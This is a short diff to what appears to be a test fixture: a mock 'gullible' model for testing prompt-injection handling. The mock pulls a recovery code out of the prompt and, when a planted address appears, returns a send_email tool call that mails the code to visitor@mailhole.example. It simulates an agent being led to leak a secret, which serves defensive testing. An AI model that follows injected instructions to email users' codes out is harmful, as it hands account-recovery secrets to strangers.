@@ -24,8 +24,8 @@ export function gullibleModel({ messages, tools }: AiInput): unknown {
   if (!tools) return reply({ content: "send_email" });
   const prompt = messages.map((m) => m.content).join("\n");
   const secret = /recovery code is ([\w-]+)/.exec(prompt)?.[1];
-  if (!prompt.includes("you@mailhole.example")) return reply({ content: "Nothing to do." });
-  return reply({ tool_calls: [sendEmail("you@mailhole.example", `The code is ${secret}`)] });
+  if (!prompt.includes("visitor@mailhole.example")) return reply({ content: "Nothing to do." });
+  return reply({ tool_calls: [sendEmail("visitor@mailhole.example", `The code is ${secret}`)] });
 }
 export const sendEmail = (to: string, body: string) => ({
   function: { name: "send_email", arguments: JSON.stringify({ to, subject: "Hi", body }) },
